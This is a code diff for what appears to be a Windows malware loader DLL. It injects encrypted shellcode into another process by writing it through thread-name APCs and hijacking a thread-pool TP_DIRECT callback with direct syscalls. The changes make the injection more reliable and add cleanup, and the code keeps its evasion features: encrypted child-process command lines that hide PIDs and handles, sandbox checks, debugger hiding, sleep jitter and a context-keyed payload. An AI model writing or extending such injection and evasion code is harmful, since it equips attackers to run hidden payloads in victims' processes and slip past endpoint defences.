+    DBG("[+] Flipped Protection From 0x%X to RX", (UINT)(uOldProt));
+
+    //
+    // (2) Queue the Callback-patch APC.
     //
     //     Target-side effect: RtlMoveMemory(g_tpInjectTarget.pTpDirectCallbackVA,
     //                                       pAllocatedAddress + cbSize - 8,
@@ -1754,28 +1913,41 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
         (PVOID)((ULONG_PTR)pAllocatedAddress + cbSize - sizeof(ULONG_PTR)));
 
     //
-    // (2) Flip the payload region to RX. The restore stub + payload both execute from here.
-    //
-    INITIALIZE_SYSCALL(g_Syscalls.ntProtectVirtualMemory);
-    ntStatus = (NTSTATUS)INVOKE_SYSCALL(g_tpInjectTarget.hProcess, &pFlipAddr, &cbFlipSize, PAGE_EXECUTE_READ, &uOldProt);
-    if (!NT_SUCCESS(ntStatus))
-    {
-        DBG("[!] NtProtectVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
-        return FALSE;
-    }
-
-    DBG("[+] Flipped Protection From 0x%X to RX", (UINT)(uOldProt));
-
-    //
-    // (3) NtAlertThread drains the patch APC so TP_DIRECT.Callback is live
-    //     before the completion packet is processed. The alertable wait
-    //     returns with STATUS_ALERTED, APCs drain, then TppWorkerThread
-    //     loops back into NtWaitForWorkViaWorkerFactory.
+    // (3) NtAlertThread drains the patch APC. The alertable wait returns with
+    //     STATUS_ALERTED, APCs drain, then TppWorkerThread loops back into
+    //     NtWaitForWorkViaWorkerFactory. Then the field is read back until it
+    //     holds the restore stub's entry: the packet below is fired only on proof.
     //
     INITIALIZE_SYSCALL(g_Syscalls.ntAlertThread);
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(g_tpInjectTarget.hThread);
     if (!NT_SUCCESS(ntStatus))
         DBG("[!] NtAlertThread Failed With Error: 0x%.8X", (UINT)(ntStatus));
+
+    for (ULONG uTry = 0; uTry <= TNC_WAIT_TIMEOUT_MS / 25; uTry++)
+    {
+        if (ReadRemoteQword(g_tpInjectTarget.hProcess, g_tpInjectTarget.pTpDirectCallbackVA, &ullCallback) &&
+            ullCallback == (ULONGLONG)((ULONG_PTR)pAllocatedAddress + WL_STUB_ENTRY_OFFSET))
+        {
+            bPatched = TRUE;
+            break;
+        }
+
+        (VOID)WlDelayMs(25, 25);
+    }
+
+    if (!bPatched)
+    {
+        // A queued user APC cannot be taken back: the region stays, or the patch would land in freed memory, and
+        // the restore APC behind it disarms the hijack again once the thread delivers both
+        *pbKeepRegion = TRUE;
+        QueueRestoreCallbackApc(pAllocatedAddress);
+        DBG("[!] The Patch APC Was Not Delivered Within %ums - Nothing Fired, A Restore APC Is Queued Behind It, The Region Stays", TNC_WAIT_TIMEOUT_MS);
+        return FALSE;
+    }
+
+    *pbKeepRegion = TRUE;                                   // from here on the target dispatches through the region
+
+    DBG("[+] TP_DIRECT.Callback Verified: 0x%p (Restore Stub Entry)", (PVOID)(ULONG_PTR)ullCallback);
 
     //
     // (4) Fire one completion packet with KeyContext pointing at the
@@ -1791,7 +1963,9 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
     );
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] NtSetIoCompletion Failed With Error: 0x%.8X", (UINT)(ntStatus));
+        DBG("[!] NtSetIoCompletion Failed With Error: 0x%.8X - Putting The Original Callback Back", (UINT)(ntStatus));
+
+        QueueRestoreCallbackApc(pAllocatedAddress);
         return FALSE;
     }
 
@@ -1808,7 +1982,7 @@ static BOOL HijackTpDirectCallback(IN PVOID pAllocatedAddress, IN SIZE_T cbSize)
 // Child hand-off
 //
 // The Writer and Flipper are new instances of this image. Everything they need travels as ONE
-// AES-256-CBC encrypted, hex-encoded message on the command line (key = SHA256(masked secret || "WLMSG"),
+// AES-256-CBC encrypted, hex-encoded message on the command line (key = SHA256(unmasked secret || "WLMSG"),
 // fresh nonce per spawn), so no target PID, handle or pointer ever appears in a process command line.
 // The three target handles travel through PS_ATTRIBUTE_HANDLE_LIST instead.
 
@@ -1886,7 +2060,7 @@ static BOOL WlGetSelfPaths(OUT WL_SELF_PATHS* p)
         return FALSE;
 
     pwszSlash = wcsrchr(p->wszImageWin32, L'\\');
-    if (!pwszSlash || (SIZE_T)(pwszSlash - p->wszImageWin32) + ARRAYSIZE(L"rundll32.exe") > MAX_PATH)
+    if (!pwszSlash || (SIZE_T)(pwszSlash - p->wszImageWin32) + 1 + ARRAYSIZE(L"rundll32.exe") > MAX_PATH)
         return FALSE;
 
     memcpy(pwszSlash + 1, L"rundll32.exe", ARRAYSIZE(L"rundll32.exe") * sizeof(WCHAR));
@@ -1975,7 +2149,7 @@ static BOOL WlSpawnChild(IN UINT32 uRole, IN OPTIONAL PVOID pAllocatedAddress, I
 
 //
 // Child side: decrypt the message in place, wipe the buffer, verify the CRC over everything after the nonce
-// (checksum included) and the role value.
+// (the checksum field itself excluded) and the role value.
 //
 static BOOL WlChildParseBuf(IN OUT UCHAR buf[WL_CHILD_MSG_ENC_LEN], OUT WL_CHILD_MSG* pMsg)
 {
@@ -2183,6 +2357,7 @@ static int WriterChildMain(IN WL_CHILD_MSG* pMsg)
     BYTE        iv[16]                          = { 0 };
     ULONG       uWrappedSize                    = 0x00;
     ULONG_PTR   uShellcodeEntry                 = 0x00;
+    BOOL        bKeepRegion                     = FALSE;
     int         iExitCode                       = -1;
 
     g_tpInjectTarget = pMsg->Target;
@@ -2245,7 +2420,8 @@ static int WriterChildMain(IN WL_CHILD_MSG* pMsg)
     WlSecureZero(key, sizeof(key));
     WlSecureZero(iv, sizeof(iv));
 
-    // A wrong key (wrong target, tampered build) decrypts to garbage: refuse to inject it
+    // A context-keyed payload opened outside its target decrypts to garbage: refuse to inject it. The CRC-32
+    // catches that and random damage; it is no MAC and stops nobody who edits the build itself.
     if (WlCrc32b(pWrappedPayload + WL_STUB_SIZE, WL_PAYLOAD_LEN) != WL_PAYLOAD_CRC)
     {
         DBG("[!] Payload Integrity Check Failed");
@@ -2271,9 +2447,19 @@ static int WriterChildMain(IN WL_CHILD_MSG* pMsg)
     DBG("[+] Writer: Shellcode Entry 0x%p Planted At Tail (Offset %lu)",
         (PVOID)uShellcodeEntry, (ULONG)(WL_STUB_SIZE + WL_PAYLOAD_LEN + WL_TAIL_PAD));
 
-    if (!WriteMemoryViaThreadNameApc(g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, pAllocatedAddress, pWrappedPayload, uWrappedSize, FALSE))
+    if (!WriteMemoryViaThreadNameApc(g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, pAllocatedAddress, pWrappedPayload, uWrappedSize, FALSE, &bKeepRegion))
     {
         DBG("[!] WriteMemoryViaThreadNameApc Failed");
+
+        // A copy APC still queued in the target thread would write into freed memory: only a region with none
+        // pending is taken back. Anything still in it is released with it.
+        if (bKeepRegion)
+            DBG("[!] Target Region 0x%p Left In Place: A Copy APC May Still Be Queued", pAllocatedAddress);
+        else
+        {
+            FreeVirtualMemory(g_tpInjectTarget.hProcess, pAllocatedAddress, uWrappedSize);
+            DBG("[+] Writer: Target Allocation Released");
+        }
         goto _END_OF_FUNC;
     }
 
@@ -2282,6 +2468,8 @@ static int WriterChildMain(IN WL_CHILD_MSG* pMsg)
     if (!WlSpawnChild(WL_ROLE_FLIPPER, pAllocatedAddress, uWrappedSize))
     {
         DBG("[!] SpawnChildProcess Failed");
+        FreeVirtualMemory(g_tpInjectTarget.hProcess, pAllocatedAddress, uWrappedSize);
+        DBG("[+] Writer: Target Allocation Released");
         goto _END_OF_FUNC;
     }
 
@@ -2306,6 +2494,7 @@ static int FlipperChildMain(IN WL_CHILD_MSG* pMsg)
 {
     PVOID   pAllocatedAddress   = NULL;
     SIZE_T  cbSize              = 0x00;
+    BOOL    bKeepRegion         = FALSE;
     int     iExitCode           = -1;
 
     g_tpInjectTarget  = pMsg->Target;
@@ -2324,9 +2513,15 @@ static int FlipperChildMain(IN WL_CHILD_MSG* pMsg)
     (VOID)WlSleepJitter();                                 // --sleep-base: last pause before the flip
 #endif
 
-    if (!HijackTpDirectCallback(pAllocatedAddress, cbSize))
+    if (!HijackTpDirectCallback(pAllocatedAddress, cbSize, &bKeepRegion))
     {
         DBG("[!] HijackTpDirectCallback Failed");
+
+        if (!bKeepRegion)
+        {
+            FreeVirtualMemory(g_tpInjectTarget.hProcess, pAllocatedAddress, (ULONG)cbSize);
+            DBG("[+] Flipper: Target Allocation Released");
+        }
         goto _END_OF_FUNC;
     }
 
@@ -2444,6 +2639,9 @@ static INT WlChildFromCommandLine(OUT WL_CHILD_MSG* pMsg)
     while (pwszBlob > pCmd->Buffer && pwszBlob[-1] != L' ' && pwszBlob[-1] != L'\t')
         pwszBlob--;
 
+    if (pwszBlob == pCmd->Buffer || pwszBlob == pwszTail)
+        return 0;                                               // one single token, or nothing: no argument at all
+
     cch = (SIZE_T)(pwszTail - pwszBlob);
     for (SIZE_T i = 0; i < cch; i++)
     {
@@ -2525,8 +2723,11 @@ BOOL WINAPI DllMain(HINSTANCE hInst, DWORD dwReason, LPVOID lpReserved)
         return TRUE;
 
     INITIALIZE_SYSCALL(scThread);
+    // ZeroBits, StackSize and MaximumStackSize are SIZE_T and travel on the stack: the casts keep their whole
+    // 64-bit slots at zero (a bare 0 is an int, and the upper half of its slot would be whatever was there before)
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hThread, THREAD_ALL_ACCESS, NULL, NtCurrentProcess(), (PVOID)(ULONG_PTR)WlGrandparentThread, NULL,
-                                        WL_SANDBOX_CHECKS ? THREAD_CREATE_FLAGS_HIDE_FROM_DEBUGGER : 0, 0, 0, 0, NULL);
+                                        (ULONG_PTR)(WL_SANDBOX_CHECKS ? THREAD_CREATE_FLAGS_HIDE_FROM_DEBUGGER : 0),
+                                        (ULONG_PTR)0, (ULONG_PTR)0, (ULONG_PTR)0, NULL);
     if (NT_SUCCESS(ntStatus))
     {
         INITIALIZE_SYSCALL(scClose);
